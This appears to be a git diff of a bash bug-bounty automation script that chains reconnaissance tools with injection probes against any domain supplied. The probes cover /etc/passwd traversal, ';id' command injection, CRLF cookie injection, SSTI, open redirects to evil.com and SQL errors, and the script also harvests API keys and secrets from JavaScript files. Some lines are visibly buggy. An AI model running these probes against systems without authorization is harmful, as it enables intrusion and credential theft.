@@ -12,7 +12,7 @@ MAGENTA='\033[0;35m'
 NC='\033[0m' # No Color
 
 # Logo
-
+clear
 # Logo
 echo -e "${BOLD}${CYAN}"
 echo -e "⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⢀⣠⢀⣀⡀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀"
@@ -25,10 +25,59 @@ echo -e "⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀�
 echo -e "${NC}"
 
 # Title
-echo -e "                    ${BOLD}${CYAN}~ ${NC}Eye"
+echo -e "                    ${BOLD}${CYAN}~ ${NC}Eye${CYAN}zik"
+echo ""
+help() {
+    echo -e "${BOLD}${CYAN}Usage:${NC} ${WHITE}./eye.sh [option(s)] <domain>${NC}"
+    echo -e "${WHITE}        (multiple options can be chained, e.g. ./eye.sh --scan --dalfox site.com)${NC}"
+    echo ""
+
+# SCAN METHODS
+echo -e "${BOLD}${CYAN}╭── SCAN METHODS ───────────────────────────────────╮${NC}"
+echo -e "${CYAN}│${NC}  ${WHITE}--help${NC}          ${CYAN}Shows the help menu${NC}"
+echo -e "${CYAN}│${NC}  ${WHITE}--scan${NC}          ${CYAN}Subdomains/gau or waymore/pars${NC}"
+echo -e "${CYAN}│${NC}  ${WHITE}--scan-deep${NC}     ${CYAN}WayMore/httpx(deep)/subfinder/gf${NC}"
+echo -e "${CYAN}│${NC}  ${WHITE}--scan-file${NC}     ${CYAN}Scan a list of domains from a file${NC}"
+echo -e "${CYAN}│${NC}  ${WHITE}--scope-scan${NC}    ${CYAN}Scan a list of domains, merged into one output${NC}"
+echo -e "${CYAN}│${NC}  ${WHITE}--lscan${NC}         ${CYAN}Subdomains/gau/pars${NC}"
+echo -e "${CYAN}│${NC}  ${WHITE}--odd-scan${NC}      ${CYAN}Alternate scan flow${NC}"
+echo -e "${CYAN}│${NC}  ${WHITE}--ts${NC}            ${CYAN}FFuF Sub domains then directories${NC}"
+echo -e "${BOLD}${CYAN}╰───────────────────────────────────────────────────╯${NC}"
 echo ""
 
-help() {
+# EXPLOITATION
+echo -e "${BOLD}${GREEN}╭── EXPLOITATION ─────────────────────────────────╮${NC}"
+echo -e "${GREEN}│${NC}  ${WHITE}--exploit${NC}       ${GREEN}Subenum + alive + params + vuln${NC}"
+echo -e "${GREEN}│${NC}  ${WHITE}--custom${NC}        ${GREEN}Custom exploit modules${NC}"
+echo -e "${GREEN}│${NC}  ${WHITE}--all${NC}           ${GREEN}Runs --scan-deep then every scanner below${NC}"
+echo -e "${BOLD}${GREEN}╰─────────────────────────────────────────────────╯${NC}"
+echo ""
+
+    # ==========================================
+    # VULNERABILITY SCANNERS
+    # ==========================================
+    echo -e "${BOLD}${MAGENTA}╭── VULNERABILITY SCANNERS ────────────────╮${NC}"
+    echo -e "${MAGENTA}│${NC}  ${WHITE}--xss${NC}           ${MAGENTA}XSS scan only (Dalfox)${NC}"
+    echo -e "${MAGENTA}│${NC}  ${WHITE}--dalfox${NC}        ${MAGENTA}Dalfox custom-payload chain (OR/SSTI/LFI/CMDi/XSS)${NC}"
+    echo -e "${MAGENTA}│${NC}  ${WHITE}--lfi${NC}           ${MAGENTA}LFI scan with LFIScanner${NC}"
+    echo -e "${MAGENTA}│${NC}  ${WHITE}--lfi-nuclei${NC}    ${MAGENTA}LFI scan with Nuclei templates${NC}"
+    echo -e "${MAGENTA}│${NC}  ${WHITE}--ssti${NC}          ${MAGENTA}SSTI scan with TPLmap${NC}"
+    echo -e "${MAGENTA}│${NC}  ${WHITE}--csrf${NC}          ${MAGENTA}CSRF (crlfuzz)${NC}"
+    echo -e "${MAGENTA}│${NC}  ${WHITE}--crlf${NC}          ${MAGENTA}CRLF injection (crlfuzz)${NC}"
+    echo -e "${MAGENTA}│${NC}  ${WHITE}--sqli2${NC}         ${MAGENTA}SQL Injection (ScanQLi)${NC}"
+    echo -e "${MAGENTA}│${NC}  ${WHITE}--sqli3${NC}         ${MAGENTA}SQL Injection (SqliSniper)${NC}"
+    echo -e "${MAGENTA}│${NC}  ${WHITE}--nuke-sqli${NC}     ${MAGENTA}SQL Injection (Nuclei + error probe)${NC}"
+    echo -e "${MAGENTA}│${NC}  ${WHITE}--or${NC}            ${MAGENTA}Open Redirect (Nuclei)${NC}"
+    echo -e "${MAGENTA}│${NC}  ${WHITE}--or-quick${NC}      ${MAGENTA}Open Redirect (quick/manual)${NC}"
+    echo -e "${MAGENTA}│${NC}  ${WHITE}--nuke-cve${NC}      ${MAGENTA}Nuclei CVE scan${NC}"
+    echo -e "${MAGENTA}│${NC}  ${WHITE}--js-secret${NC}     ${MAGENTA}SecretFinder scan on JS files${NC}"
+    echo -e "${MAGENTA}│${NC}  ${WHITE}--keys${NC}          ${MAGENTA}Dump API keys from JS files (mantra)${NC}"
+    echo -e "${BOLD}${MAGENTA}╰──────────────────────────────────────────╯${NC}"
+    echo ""
+
+    exit 0
+}
+help_old() {
     echo -e "${BOLD}${CYAN}Usage:${NC} ${WHITE}./eye.sh [option]${NC}"
     echo ""
 
@@ -69,7 +118,6 @@ if [ "$1" == "--help" ]; then
     help
 fi
 
-domain=$2
 
 
 vuln1() {
@@ -116,6 +164,7 @@ vuln1() {
     cat output/$domain/raw_urls.txt | gf sqli |uro | gxss |anew output/$domain/sqli.txt
     cat output/$domain/raw_urls.txt | gf ssti > output/$domain/ssti.txt
     cat output/$domain/raw_urls.txt | gf ssrf > output/$domain/ssrf.txt
+    cat output/$domain/raw_urls.txt | gf csrf > output/$domain/csrf.txt
     cat output/$domain/raw_urls.txt | gf idor > output/$domain/idor.txt
     cat output/$domain/raw_urls.txt | gf xss | sort | uniq > output/$domain/xss.txt
     echo -e "$green [+]$magenta Compacting... "
@@ -129,10 +178,27 @@ vuln1() {
     echo -e "$yellow [+]$CYAN${BOLD} [!] Crawling Subdomains [!] "
     katana -list output/$domain/subs_alive.txt | anew output/$domain/Spidered_subs.txt
     cat output/$domain/Spidered_subs.txt | gf xss | anew output/$domain/xss.txt
+
+    while IFS= read -r url; do
+        filename="output/$domain/js_files/$(basename "$url")"
+        echo "Downloading: $url -> $filename"
+        curl -s "$url" -o "$filename"
+    done < output/$domain/js.txt
     dirsearch -l ~/eye/output/$domain/subs_alive.txt -e conf,config,bak,backup,swp,old,db,sql,asp,aspx,aspx~,asp~,py,py~,rb,rb~,php,php~,bak,bkp,cache,cgi,conf,csv,html,inc,jar,js,json,jsp,jsp~,lock,log,rar,old,sql,sql.gz,sql.zip,sql.tar.gz,sql~,swp,swp~,tar,tar.bz2,tar.gz,txt,wadl,zip,log,xml,js,json --deep-recursive --force-recursive --exclude-sizes=0B --random-agent --full-url -o ~/eye/output/$domain/hidden_dir.txt
 
 }
-
+dalfox() {
+    echo -e "$CYAN${BOLD} \n [!] DALFOX scan: \n${NC}"
+    cat output/$domain/or.txt 2>/dev/null | dalfox pipe --custom-payload 'https://example.com@evil.com' --custom-payload 'evil.com%2F' --grep 'evil.com' | anew output/$domain/or_vuln.txt
+    cat output/$domain/raw_urls.txt | grep "?" | grep -i "php" | dalfox pipe --custom-payload '{{7*7}}' --grep '49' | anew output/$domain/dalfox_vuln.txt
+    cat output/$domain/lft.txt  | dalfox pipe --custom-payload '../../../../etc/passwd' --custom-payload '....//....//....//etc/passwd' --grep 'root:.*:0:0:' | anew output/$domain/lfi_vuln.txt
+    cat output/$domain/csrf.txt | dalfox pipe --custom-payload '%0d%0aSet-Cookie:%20pwned=1' --grep 'pwned=1' | anew output/$domain/csrf_vuln.txt
+    cat output/$domain/sqli.txt| dalfox pipe --custom-payload "'" --grep 'SQL syntax\|mysql_fetch\|ORA-01756\|PostgreSQL.*ERROR' | anew output/$domain/sqli_vuln.txt
+    cat output/$domain/xss.txt| dalfox pipe --custom-payload ';id' --custom-payload '|id' --custom-payload '`id`' --grep 'uid=.*gid=' | anew output/$domain/cmdinj_vuln.txt
+    #cat output/$domain/csrf.txt| dalfox pipe --custom-payload 'an interastsh url'
+    cat output/$domain/xss.txt | dalfox pipe | anew output/$domain/xss_vuln.txt
+    found output/$domain/dalfox_vuln.txt "Dalfox hits"
+}
 vuln2() {
     mkdir -p output/$domain/xray
     echo -e "$CYAN$HTTP Scanning ${NC}"
@@ -279,23 +345,7 @@ of() {
     katana -list output/$domain/subs_alive.txt | anew output/$domain/Spidered_subs.txt
     cat output/$domain/Spidered_subs.txt | gf xss | anew output/$domain/xss.txt
 }
-xss() {
-    echo -e "$green${BOLD} \n [!] XSS Scan: \n${NC}"
-    cat output/$domain/gxss_dump.txt | dalfox pipe | anew output/$domain/VULN_xss.txt
-    [ -s output/$domain/VULN_xss.txt ] && echo -e "$yellow${BOLD} [+] FOUND VULN XSS [+] Check output/$domain/VULN_xss.txt for output ${NC}" || echo  -e "$RED [+] No XSS Found[+] ${NC}"
-}
-ssti() {
-    echo -e "$yellow${BOLD} \n [!] SSTI Scan: \n$CYAN"
-    for url in $(cat output/$domain/gxss_dump.txt); do python3.9 tools/tplmap/tplmap.py -u $url; anew output/$domain/VULN_ssti; done
-    [ -s output/$domain/VULN_ssti.txt ] && echo -e "$green${BOLD} [+] FOUND VULN SSTI [+] Check output/$domain/VULN_ssti.txt for output ${NC}" || echo -e "$RED [+] No SSTI Found[+] ${NC}"
 
-}
-keys(){
-        echo -e "$CYAN${BOLD} [!]$green Dumping API Keys $CYAN[!] ${NC}"
-        cat output/$domain/js.txt | mantra | anew output/$domain/api_keys.txt
-        main_loop
-
-}
 touchy_scan() {
     if [[ ${domain:0:5} == "https" ]]; then
             domain=${domain:8:${#domain}-8}
@@ -347,10 +397,7 @@ touchy_scan() {
     cat output/$domain/subs.txt| httpx -silent | anew output/$domain/subs_alive.txt #dirsearch makes you use the full path dir /root/eye/output/... instead of output/....
     cat output/$domain/Spidered_subs.txt | gf xss | anew output/$domain/xss.txt
 }
-lfi() {
-    echo -e "$CYAN${BOLD} \n [!] LFI Scan: \n$yellow" # check the LFIscanner dir for an output / should edit the LFIscanner.py and have it output the "VULN" to a file
-    for url in $(cat output/$domain/lfi_qsr.txt); do python3 tools/LFIscanner/LFIscanner.py -t $url -p tools/LFIscanner/payloads.txt; print $url; anew output/$domain/VULN_lfi; done
-}
+
 dcan(){ # Make sure installed these gf patterns in ~/.gf/ https://github.com/00xZ/GFpattren
     echo -e "${CYAN}${BOLD}    ~ ${CYAN}[ ${BLUE}Z${CYAN}.${BLUE}S${CYAN}H ${CYAN}] ~ ${NC}"
     echo -e "$BLUE${BOLD} [!] Running Subfinder/GAU to custom GF patterns"
@@ -459,6 +506,7 @@ cat output/$domain/raw_urls.txt | gf lfi | anew output/$domain/lfi.txt
 
     echo -e "$yellow [+]$green Finding Hidden Files "
     cat output/$domain/raw_urls.txt | grep --color=auto -E "\.xls|\.xml|\.xlsx|\.pdf|\.sql|\.doc|\.docx|\.pptx|\.txt|\.zip|\.tar.gz|\.tgz|\.bak|\.7z|\.rar" | anew output/$domain/hidden_files.txt
+    js_secrets
 
     echo -e "${BOLD} $BLUE [+]$green Done $BLUE [+] "
 
@@ -501,32 +549,8 @@ scan_file(){ # Loop through a list of domains from a file
 
     echo -e "$green[✔] Finished scanning all domains in '$domain'.$NC"
 }
-csrf() {
-    echo -e "$CYAN${BOLD} \n [!] CSRF Scan: \n${NC}"
-    crlfuzz -l output/$domain/subs_alive.txt -o output/$domain/VULN_csrf.txt
-    [ -s output/$domain/VULN_csrf.txt ] && echo -e "$green${BOLD} [+] FOUND VULN CSRF [+] Check output/$domain/VULN_csrf.txt for output ${NC}" || echo -e "$RED [+] No CSRF Found[+] ${NC}"
-}
-dbinj() { # ignore
-    echo -e "$CYAN${BOLD} \n [!] Injection Database Params: \n${NC}"
-    cat output/$domain/sqli.txt
-    python3 /root/HBSLI/inject.py -l output/$domain/sqli.txt -p /root/HBSLI/payloads.txt -H /root/HBSLI/headers.txt | anew output/$domain/vVULN_sqli
-    [ -s output/$domain/VULN_sqli.txt ] && echo -e "$green${BOLD} [+] FOUND VULN sqli [+] Check output/$domain/VULN_sqli.txt for output ${NC}" || echo -e "$RED [+] No sqli Found[+] ${NC}"
-}
-dbinj2() { ## can ignore 
-    echo -e "$CYAN${BOLD} \n [!] Injection Database Params: \n${NC}"
-    #cat output/$domain/sqli.txt
-    #python3 /root/HBSLI/inject.py -l output/$domain/sqli.txt -p /root/HBSLI/payloads.txt -H /root/HBSLI/headers.txt | anew output/$domain/vVULN_sqli
-    for url in $(cat output/$domain/sqli.txt); do python3 tools/ScanQLi/scanqli.py -u $url -o output/$domain/VULN_sqli; print $url; anew output/$domain/VULN_sqli; done
-    [ -s output/$domain/VULN_sqli.txt ] && echo -e "$green${BOLD} [+] FOUND VULN sqli [+] Check output/$domain/VULN_sqli.txt for output ${NC}" || echo -e "$RED [+] No sqli Found[+] ${NC}"
-}
-sqli_sniper() {
-    echo -e "$CYAN${BOLD} \n [!] Injection Database Params: \n${NC}"
-    #cat output/$domain/sqli.txt
-    python3 tools/SqliSniper/sqlisniper.py --payload tools/SqliSniper/payloads.txt --headers tools/SqliSniper/headers.txt -r output/$domain/sqli.txt | anew output/$domain/VULN_sqli
-    [ -s output/$domain/VULN_sqli.txt ] && echo -e "$green${BOLD} [+] FOUND VULN sqli [+] Check output/$domain/VULN_sqli.txt for output ${NC}" || echo -e "$RED [+] No sqli Found[+] ${NC}"
-    ##run sqlmap here? sure
-    #for url in $(cat output/$domain/VULN_sqli.txt); do sqlmap -u $url --batch --level=3 --risk=3 --dump; print $url; anew output/$domain/Database_dump.txt; done
-}
+
+
 secrets() {
     echo -e "$CYAN${BOLD} \n [!] SecretFinder scan on JS files: \n${NC}"
 
@@ -541,11 +565,13 @@ secrets() {
     while IFS= read -r js_url || [[ -n "$js_url" ]]; do
         [ -z "$js_url" ] && continue
         fname=$(echo "$js_url" | md5sum | cut -d' ' -f1)
-        python3 SecretFinder.py -i "$js_url" -o cli 2>/dev/null | anew output/$domain/secrets/"$fname".txt
+        python3 ~/tools/SecretFinder/SecretFinder.py -i "$js_url" -o cli 2>/dev/null | anew output/$domain/secrets/"$fname".txt
     done < output/$domain/js.txt
 
     cat output/$domain/secrets/*.txt 2>/dev/null | anew output/$domain/secrets_all.txt
     found output/$domain/secrets_all.txt "possible secrets"
+    echo -e "$CYAN${BOLD} [!]$green Dumping API Keys $CYAN[!] ${NC}"
+    cat output/$domain/js.txt | mantra | anew output/$domain/api_keys.txt
 }
 
 scope_scan() { # Loop through a list of domains/URLs from a file, merging everything into ONE output folder
@@ -604,17 +630,12 @@ scope_scan() { # Loop through a list of domains/URLs from a file, merging everyt
     echo -e "$yellow     You can now run --or/--xss/--sqli/--lfi/--nuke/--hailmary against it with: $0 <option> $outname${NC}"
 }
 
-or_nuclei() {
-    echo -e "$CYAN${BOLD} \n [!] Open Redirect Scan: \n${NC}"
-    cat output/$domain/or.txt | uro | qsreplace "https://evil.com" | httpx -silent -fr -mr "https://evil.com" | anew output/$domain/VULN_or.txt
-    cat output/$domain/or.txt | nuclei -tags redirect | anew output/$domain/vuln_nuclei_or.txt
-    found output/$domain/VULN_or.txt "Open Redirect"
-}
+
 
 nuke_cve() {
     echo -e "$CYAN${BOLD} \n [!] Nuclei CVE scan: \n${NC}"
-    #nuclei -l output/$domain/subs_200.txt -tags cve -s critical,high,medium,low | anew output/$domain/cve.txt
-    #found output/$domain/cve.txt "CVEs"
+    nuclei -l output/$domain/subs_200.txt -tags cve -s critical,high,medium,low | anew output/$domain/cve.txt
+    found output/$domain/cve.txt "CVEs"
 }
 
 sqli_nuclei() {
@@ -629,19 +650,12 @@ sqli_nuclei() {
     echo -e "$green [+]$CYAN Nuclei SQLi templates ${NC}"
     cat output/$domain/sqli.txt | nuclei -tags sqli | anew output/$domain/sqli_vuln.txt
 
-    cat output/$domain/raw_urls.txt | grep -i 'ogin' | anew output/$domain/login_pages.txt
+    #cat output/$domain/raw_urls.txt | grep -i 'ogin' | anew output/$domain/login_pages.txt
 
     found output/$domain/sqli_vuln.txt "SQLi"
 }
-lfi_scanner() {
-    echo -e "$CYAN${BOLD} \n [!] LFI Scan: \n$yellow" # check the LFIscanner dir for an output / should edit the LFIscanner.py and have it output the "VULN" to a file
-    for url in $(cat output/$domain/lfi_qsr.txt); do python3 tools/LFIscanner/LFIscanner.py -t $url -p tools/LFIscanner/payloads.txt; print $url; anew output/$domain/VULN_lfi; done
-}
-csrf2() {
-    echo -e "$CYAN${BOLD} \n [!] CSRF Scan: \n${NC}"
-    crlfuzz -l output/$domain/subs_alive.txt -o output/$domain/VULN_csrf.txt
-    [ -s output/$domain/VULN_csrf.txt ] && echo -e "$green${BOLD} [+] FOUND VULN CSRF [+] Check output/$domain/VULN_csrf.txt for output ${NC}" || echo -e "$RED [+] No CSRF Found[+] ${NC}"
-}
+
+
 sqli_inj_hbsli() { # ignore
     echo -e "$CYAN${BOLD} \n [!] Injection Database Params: \n${NC}"
     cat output/$domain/sqli.txt
@@ -663,6 +677,26 @@ sqli_sniper() {
     ##run sqlmap here? sure
     #
 }
+
+
+crlffuzz() {
+    echo -e "$CYAN${BOLD} \n [!] CRLF scan: \n${NC}"
+    if [ ! -s output/$domain/xss.txt ]; then
+        echo -e "$RED [-] No xss.txt yet — run --xss first (crlf reuses that URL list).${NC}"
+        return 1
+    fi
+    crlfuzz --list output/$domain/xss.txt --output output/$domain/crlf-results.txt
+    found output/$domain/crlf-results.txt "CRLF"
+}
+csrf2() {
+    echo -e "$CYAN${BOLD} \n [!] CSRF Scan: \n${NC}"
+    cat output/$domain/subs_alive.txt | httpx -silent -mc 200 -include-response-header -tls-grab 2>/dev/null | httpx -silent -H "Cookie:" -vhost 2>/dev/null | anew output/$domain/csrf_vuln.txt
+    cat output/$domain/subs_alive.txt | nuclei -tags csrf | anew output/$domain/csrf_vuln.txt
+}
+lfi() {
+    echo -e "$CYAN${BOLD} \n [!] LFI Scan: \n$yellow" # check the LFIscanner dir for an output / should edit the LFIscanner.py and have it output the "VULN" to a file
+    for url in $(cat output/$domain/lfi_qsr.txt); do python3 /root/tools/LFIscanner/LFIscanner.py -t $url -p /root/tools/LFIscanner/payloads.txt; print $url; anew output/$domain/VULN_lfi; done
+}
 lfi_nuclei() {
     echo -e "$CYAN${BOLD} \n [!] LFI scan: \n${NC}"
     if [ ! -s output/$domain/lfi.txt ]; then
@@ -674,51 +708,153 @@ lfi_nuclei() {
     found output/$domain/lfi_vuln.txt "LFI"
 }
 
-crlffuzz() {
-    echo -e "$CYAN${BOLD} \n [!] CRLF scan: \n${NC}"
-    if [ ! -s output/$domain/xss.txt ]; then
-        echo -e "$RED [-] No xss.txt yet — run --xss first (crlf reuses that URL list).${NC}"
+xss() {
+    echo -e "$green${BOLD} \n [!] XSS Scan: \n${NC}"
+    cat output/$domain/gxss_dump.txt | dalfox pipe | anew output/$domain/VULN_xss.txt
+    [ -s output/$domain/VULN_xss.txt ] && echo -e "$yellow${BOLD} [+] FOUND VULN XSS [+] Check output/$domain/VULN_xss.txt for output ${NC}" || echo  -e "$RED [+] No XSS Found[+] ${NC}"
+}
+ssti() {
+    echo -e "$yellow${BOLD} \n [!] SSTI Scan: \n$CYAN"
+    for url in $(cat output/$domain/gxss_dump.txt); do python3.9 tools/tplmap/tplmap.py -u $url; anew output/$domain/VULN_ssti; done
+    [ -s output/$domain/VULN_ssti.txt ] && echo -e "$green${BOLD} [+] FOUND VULN SSTI [+] Check output/$domain/VULN_ssti.txt for output ${NC}" || echo -e "$RED [+] No SSTI Found[+] ${NC}"
+
+}
+or_nuclei() {
+    echo -e "$CYAN${BOLD} \n [!] Open Redirect Scan: \n${NC}"
+    cat output/$domain/or.txt | uro | qsreplace "https://evil.com" | httpx -silent -fr -mr "https://evil.com" | anew output/$domain/VULN_or.txt
+    cat output/ | nuclei -tags redirect | anew output/$domain/vuln_nuclei_or.txt
+    found output/$domain/VULN_or.txt "Open Redirect"
+}
+or_oldfasioned() {
+    echo -e "$CYAN${BOLD} \n [!] Open Redirect: \n${NC}"
+    cat output/$domain/or.txt| grep "=" | dedupe | qsreplace 'http://example.com' | httpx -fr -title -match-string 'Example Domain' | anew output/$domain/VULN_or.txt
+    cat output/$domain/or,txt | grep -a -i \=http | qsreplace 'http://evil.com' | while read host; do curl -s -L "$host" -I | grep "http://evil.com" && echo -e "$host \033[0;31mVulnerable\n"; done
+}
+keys(){
+        echo -e "$CYAN${BOLD} [!]$green Dumping API Keys $CYAN[!] ${NC}"
+        cat output/$domain/js.txt | mantra | anew output/$domain/api_keys.txt
+}
+js_secrets() {
+    echo -e "$CYAN${BOLD} \n [!] JS Secret Pattern Scan: \n${NC}"
+
+    mkdir -p output/$domain/js_files
+    output_file="output/$domain/js_secrets.txt"
+    : > "$output_file"   # truncate/create fresh each run
+
+    declare -A patterns
+    patterns=(
+        ["API Key"]='[A-Za-z0-9]{32}'
+        ["Credentials"]='(password|passwd|pwd|user|key|username|usr|email|e-mail|mail)[[:space:]]*=[[:space:]]*["\047]?([A-Za-z0-9@#$%^&*()_+:\-]+)'
+        ["Personal Data"]='(name|email|phone)[[:space:]]*=[[:space:]]*["\047]?([^"\047 >]+)'
+        ["Token"]='[A-Za-z0-9_\-]{64}'
+        ["URL"]='http[s]?://[A-Za-z0-9.-]+/?[A-Za-z0-9/_?&=-]*'
+        ["Custom Pattern"]='(access_key|access_token|admin_pass|admin_user|algolia_admin_key|algolia_api_key|alias_pass|alicloud_access_key|amazon_secret_access_key|amazonaws|ansible_vault_password|aos_key|api_key|api_key_secret|api_key_sid|api_secret|api\.googlemaps AIza|apidocs|apikey|apiSecret|app_debug|app_id|app_key|app_log_level|app_secret|appkey|appkeysecret|application_key|appsecret|appspot|auth_token|authorizationToken|authsecret|aws_access|aws_access_key_id|aws_bucket|aws_key|aws_secret|aws_secret_key|aws_token|AWSSecretKey|b2_app_key|bashrc password|bintray_apikey|bintray_gpg_password|bintray_key|bintraykey|bluemix_api_key|bluemix_pass|browserstack_access_key|bucket_password|bucketeer_aws_access_key_id|bucketeer_aws_secret_access_key|built_branch_deploy_key|bx_password|cache_driver|cache_s3_secret_key|cattle_access_key|cattle_secret_key|certificate_password|ci_deploy_password|client_secret|client_zpk_secret_key|clojars_password|cloud_api_key|cloud_watch_aws_access_key|cloudant_password|cloudflare_api_key|cloudflare_auth_key|cloudinary_api_secret|cloudinary_name|codecov_token|config|conn\.login|connectionstring|consumer_key|consumer_secret|credentials|cypress_record_key|database_password|database_schema_test|datadog_api_key|datadog_app_key|db_password|db_server|db_username|dbpasswd|dbpassword|dbuser|deploy_password|digitalocean_ssh_key_body|digitalocean_ssh_key_ids|docker_hub_password|docker_key|docker_pass|docker_passwd|docker_password|dockerhub_password|dockerhubpassword|dot-files|dotfiles|droplet_travis_password|dynamoaccesskeyid|dynamosecretaccesskey|elastica_host|elastica_port|elasticsearch_password|encryption_key|encryption_password|env\.heroku_api_key|env\.sonatype_password|eureka\.awssecretkey)[a-z0-9_ .,\-]{0,25}(=|>|:=|\|\|:|<=|=>|:).{0,5}["\047]([0-9a-zA-Z\-_+=]{8,64})["\047]'
+    )
+
+    if [ ! -s output/$domain/js.txt ]; then
+        echo -e "$yellow [+]$green Pulling .js URLs from raw_urls.txt ${NC}"
+        cat output/$domain/raw_urls.txt | grep -i -E "\.js" | egrep -v "\.json|\.jsp" | anew output/$domain/js.txt
+    fi
+
+    if [ ! -s output/$domain/js.txt ]; then
+        echo -e "$RED [-] No JS URLs found in output/$domain/js.txt — run --scan/--cscan first.${NC}"
         return 1
     fi
-    crlfuzz --list output/$domain/xss.txt --output output/$domain/crlf-results.txt
-    found output/$domain/crlf-results.txt "CRLF"
-}
 
-dalfox() {
-    echo -e "$CYAN${BOLD} \n [!] DALFOX scan: \n${NC}"
-    cat output/$domain/or.txt 2>/dev/null | dalfox pipe --custom-payload 'https://example.com@evil.com' --custom-payload 'evil.com%2F' --grep 'evil.com' | anew output/$domain/or_vuln.txt
-    cat output/$domain/raw_urls.txt | grep "?" | grep -i "php" | dalfox pipe --custom-payload '{{7*7}}' --grep '49' | anew output/$domain/dalfox_vuln.txt
-    found output/$domain/dalfox_vuln.txt "Dalfox hits"
+    echo -e "$green [+]$CYAN Downloading JS files ${NC}"
+    while IFS= read -r url || [[ -n "$url" ]]; do
+        [ -z "$url" ] && continue
+        fname=$(echo "$url" | md5sum | cut -d' ' -f1)
+        filename="output/$domain/js_files/${fname}.js"
+        [ -f "$filename" ] && continue
+        curl -s "$url" -o "$filename"
+    done < output/$domain/js.txt
+
+    echo -e "$green [+]$CYAN Scanning JS files for secrets ${NC}"
+    for file in output/$domain/js_files/*.js; do
+        [ -e "$file" ] || continue
+        for label in "${!patterns[@]}"; do
+            if grep -P -i "${patterns[$label]}" "$file" >/dev/null 2>&1; then
+                echo "[$label] found in $file:" >> "$output_file"
+                grep -Po -i "${patterns[$label]}" "$file" >> "$output_file"
+                echo "" >> "$output_file"
+            fi
+        done
+    done
+
+    found "$output_file" "JS secrets"
 }
-if [ "$1" == "--scan" ]; then
-    vuln1
-elif [ "$1" == "--scan-deep" ]; then
-    dcan
-elif [ "$1" == "--scan-file" ]; then
-    scan_file
-elif [ "$1" == "--exploit" ]; then
-    vuln2
-elif [ "$1" == "--lscan" ]; then
-    lscan
-elif [ "$1" == "--odd-scan" ]; then
-    of
-elif [ "$1" == "--ts" ]; then
-    touchy_scan
-elif [ "$1" == "--xss" ]; then
-    xss
-elif [ "$1" == "--ssti" ]; then
-    ssti
-elif [ "$1" == "--sqli" ]; then
-    sqli
-elif [ "$1" == "--lfi" ]; then
-    lfi
-elif [ "$1" == "--csrf" ]; then
-    csrf
-elif [ "$1" == "--database" ]; then
-    dbinj
-elif [ "$1" == "--database2" ]; then
-    dbinj2
-else
-    echo -e "${RED}Unknown option: $1 ${NC}"
+domain=""
+actions=()
+all_actions=(
+    --scan-deep
+    --sqli2
+    --sqli3
+    --nuke-sqli
+    --or
+    --or-quick
+    --xss
+    --ssti
+    --lfi
+    --lfi-nuclei
+    --csrf
+    --crlf
+    --js-secret
+    --keys
+    --nuke-cve
+    --dalfox
+)
+
+for arg in "$@"; do
+    if [[ $arg == "--all" ]]; then
+        actions+=("${all_actions[@]}")
+    elif [[ $arg == --* ]]; then
+        actions+=("$arg")
+    else
+        if [ -z "$domain" ]; then
+            domain="$arg"
+        fi
+    fi
+done
+
+if [ "${#actions[@]}" -eq 0 ]; then
     help
 fi
+
+run_action() {
+    case "$1" in
+        --help)        help ;;
+        --scan)        vuln1 ;;
+        --scan-deep)   dcan ;;
+        --scan-file)   scan_file ;;
+        --scope-scan)  scope_scan ;;
+        --exploit)     vuln2 ;;
+        --lscan)       lscan ;;
+        --odd-scan)    of ;;
+        --js)    js_secrets ;;
+        --ts)          touchy_scan ;;
+        --sqli2)       sqli_inj_scanqli ;;
+        --sqli3)       sqli_sniper ;;
+        --nuke-sqli)   sqli_nuclei ;;
+        --or)          or_nuclei ;;
+        --or-quick)    or_oldfasioned ;;
+        --xss)         xss ;;
+        --ssti)        ssti ;;
+        --lfi)         lfi ;;
+        --lfi-nuclei)  lfi_nuclei ;;
+        --csrf)        csrf2 ;;
+        --crlf)        crlffuzz ;;
+        --js-secret)   secrets ;;
+        --keys)        keys ;;
+        --nuke-cve)    nuke_cve ;;
+        --dalfox|--df-exploit) dalfox ;;
+        *)
+            echo -e "${RED}Unknown option: $1${NC}"
+            ;;
+    esac
+}
+
+for action in "${actions[@]}"; do
+    run_action "$action"
+done
+
